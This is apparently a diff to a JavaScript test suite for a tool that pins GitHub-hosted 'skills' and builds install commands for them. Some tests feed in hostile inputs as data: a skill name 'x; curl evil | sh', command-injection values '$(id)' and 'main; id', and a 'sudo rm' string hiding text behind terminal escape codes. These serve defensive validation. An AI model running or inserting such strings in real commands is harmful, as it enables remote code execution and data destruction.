@@ -27,6 +27,8 @@ import { vet } from "./vet.mjs";
 
 const C1 = "1".repeat(40);
 const C2 = "2".repeat(40);
+const C3 = "3".repeat(40);
+const ORDER = [C1, C2, C3];
 
 const skillMd = (name, description, body = "Body.") => `---\nname: ${name}\ndescription: ${description}\n---\n\n# ${name}\n\n${body}\n`;
 
@@ -48,7 +50,7 @@ const V2 = {
 };
 delete V2["skills/web/glass-ui/SKILL.md"];
 
-function fakeRepo({ head = C1, commits = { [C1]: V1, [C2]: V2 }, tamper = null } = {}) {
+function fakeRepo({ head = C1, commits = { [C1]: V1, [C2]: V2, [C3]: V2 }, tamper = null } = {}) {
 	const state = { head, calls: [] };
 	const files = (commit) => commits[commit] ?? {};
 	const transport = {
@@ -58,9 +60,15 @@ function fakeRepo({ head = C1, commits = { [C1]: V1, [C2]: V2 }, tamper = null }
 			let m = path.match(/^repos\/acme\/skills\/commits\/(.+)$/);
 			if (m) {
 				const ref = decodeURIComponent(m[1]);
-				const sha = ref === "main" ? state.head : ref;
+				const sha = ref === "main" ? state.head : (Object.keys(commits).find((c) => c.startsWith(ref)) ?? ref);
 				if (!commits[sha]) throw new ShelfError(`not found on GitHub: ${path}`);
 				return { sha, commit: { committer: { date: "2026-12-01T00:00:00Z" } } };
+			}
+			m = path.match(/^repos\/acme\/skills\/compare\/(\w+)\.\.\.(.+)$/);
+			if (m) {
+				const [a, b] = [m[1], m[2] === "main" ? state.head : m[2]];
+				const d = ORDER.indexOf(b) - ORDER.indexOf(a);
+				return { status: ORDER.indexOf(a) < 0 ? "diverged" : d > 0 ? "ahead" : d === 0 ? "identical" : "behind" };
 			}
 			m = path.match(/^repos\/acme\/skills\/git\/trees\/(\w+)\?recursive=1$/);
 			if (m) {
@@ -205,8 +213,9 @@ test("refresh reports changes and re-pins only with apply, keeping hand edits", 
 	assert.equal(shelf.repos[0].commit, C1, "a dry run does not re-pin");
 
 	await assert.rejects(refresh(fake.transport, shelf, "acme/skills", { apply: true }), /--apply needs a repository and --to/);
+	await assert.rejects(refresh(fake.transport, shelf, "acme/skills", { apply: true, to: "main" }), /--to needs a commit SHA/);
 	// Upstream moves on after the preview; apply still pins the previewed commit.
-	fake.state.head = C1;
+	fake.state.head = C3;
 	const [applied] = await refresh(fake.transport, shelf, "acme/skills", { apply: true, to: dry.to });
 	assert.ok(applied.applied);
 	assert.equal(shelf.repos[0].commit, C2);
@@ -313,10 +322,12 @@ test("search survives task words that are Object.prototype keys", () => {
 test("upstream names never reach shell text unchecked", () => {
 	const e = entryFromSkill({ path: "skills/ok-folder/SKILL.md", sha: "abc", text: skillMd("x; curl evil | sh", "Does a thing.") });
 	assert.equal(e.name, "ok-folder");
+	assert.equal(e.name_from_folder, true);
 	const repo = { owner: "acme", repo: "skills", commit: C1, skills: [] };
-	assert.equal(installCommand(repo, { name: "ok-folder" }), `npx skills add acme/skills@${C1} --skill ok-folder`);
-	assert.throws(() => installCommand(repo, { name: "$(id)" }), /refusing to build an install command/);
-	assert.throws(() => installCommand({ ...repo, commit: "main; id" }, { name: "x" }), /refusing/);
+	assert.equal(installCommand(repo, { name: "ok", path: "skills/ok" }), `npx skills add acme/skills@${C1} --skill ok`);
+	assert.throws(() => installCommand(repo, { name: "$(id)", path: "skills/x" }), /unusual characters/);
+	assert.throws(() => installCommand(repo, { name: "x", path: "skills/$(id)" }), /unusual characters/);
+	assert.throws(() => installCommand({ ...repo, commit: "main; id" }, { name: "x", path: "x" }), /unusual characters/);
 });
 
 test("writeInCache refuses backslashes, dot segments and symlinked folders", async () => {
@@ -412,4 +423,63 @@ test("concurrent shelf edits both survive", async () => {
 	await Promise.all([slow("x"), slow("y")]);
 	const saved = JSON.parse(await readFile(file, "utf8"));
 	assert.deepEqual(saved.repos[0].skills.map((s) => s.uses), [1, 1]);
+});
+
+test("a pinned SHA must be in the tracked branch's history", async () => {
+	const fork = "4".repeat(40);
+	const { transport } = fakeRepo({ head: C2, commits: { [C1]: V1, [C2]: V2, [fork]: V1 } });
+	await assert.rejects(shelve(transport, emptyShelf(), `acme/skills@${fork}`), /not in the history of acme\/skills main/);
+	const ok = await shelve(transport, emptyShelf(), "acme/skills@1111111");
+	assert.equal(ok.commit, C1);
+	assert.equal(ok.ref, "main", "a short SHA still tracks the default branch");
+});
+
+test("without a token or gh, a 404 is still a not-found answer", async () => {
+	const fetchImpl = async () => ({ ok: false, status: 404, arrayBuffer: async () => new ArrayBuffer(0) });
+	const gh = async () => {
+		throw new ShelfError("gh api x: spawn gh ENOENT");
+	};
+	const t = createTransport({ fetchImpl, env: {}, gh });
+	await assert.rejects(t.api("repos/o/r/commits/main%2Fskills"), /not found on GitHub/);
+	const commitOk = async (url) =>
+		url.endsWith(`commits/${encodeURIComponent("main")}`)
+			? { ok: true, status: 200, arrayBuffer: async () => Buffer.from(JSON.stringify({ sha: C1 })) }
+			: { ok: false, status: 404, arrayBuffer: async () => new ArrayBuffer(0) };
+	const t2 = createTransport({ fetchImpl: commitOk, env: {}, gh });
+	assert.deepEqual(await resolveTreePath(t2, { owner: "o", repo: "r" }, ["main", "skills", "x"]), { ref: "main", only: "skills/x" });
+});
+
+test("blob links name the folder, malformed escapes are a clean error", () => {
+	assert.deepEqual(parseRepo("https://github.com/a/b/blob/main/skills/x/SKILL.md").treePath, ["main", "skills", "x"]);
+	assert.throws(() => parseRepo("https://github.com/a/b/tree/ma%zz"), /not a valid GitHub URL/);
+});
+
+test("unknown options are refused instead of eating the next word", async () => {
+	await assert.rejects(main(["fetch", "--verbose", "x"], { env: { SKILL_SHELF_FILE: "/nonexistent/shelf.json" }, transport: {}, out: () => {} }), /unknown option --verbose/);
+});
+
+test("writeInCache allows names that merely start with two dots, refuses device names", async () => {
+	const cache = await mkdtemp(join(tmpdir(), "shelf-cache-"));
+	const ok = await writeInCache(cache, "r@1/..notes/a.md", Buffer.from("x"));
+	assert.ok(ok.endsWith(join("..notes", "a.md")));
+	await assert.rejects(writeInCache(cache, "r@1/CON.md", Buffer.from("x")), /unsafe path/);
+	await assert.rejects(writeInCache(cache, "r@1/dir./a.md", Buffer.from("x")), /unsafe path/);
+});
+
+test("install commands for dot-named repos and folder-named skills", () => {
+	const repo = { owner: "acme", repo: ".github", commit: C1, skills: [] };
+	assert.equal(installCommand(repo, { name: "x", path: "skills/x" }), `npx skills add acme/.github@${C1} --skill x`);
+	assert.equal(
+		installCommand(repo, { name: "my-skill", path: "skills/my-skill", name_from_folder: true }),
+		`npx skills add https://github.com/acme/.github/tree/${C1}/skills/my-skill`,
+	);
+});
+
+test("folders with control characters stay off the shelf; vet excerpts are escaped", async () => {
+	const bad = { ...V1, "skills/a\u001b[2Kb/SKILL.md": skillMd("ab", "Sneaky.") };
+	const { transport } = fakeRepo({ commits: { [C1]: bad } });
+	const repo = await shelve(transport, emptyShelf(), "acme/skills");
+	assert.ok(!repo.skills.some((s) => s.path.includes("\u001b")));
+	const f = vet("sudo rm x \u001b[2K\u001b[1Ahidden");
+	assert.ok(f[0].excerpt.includes("<U+001B>"));
 });
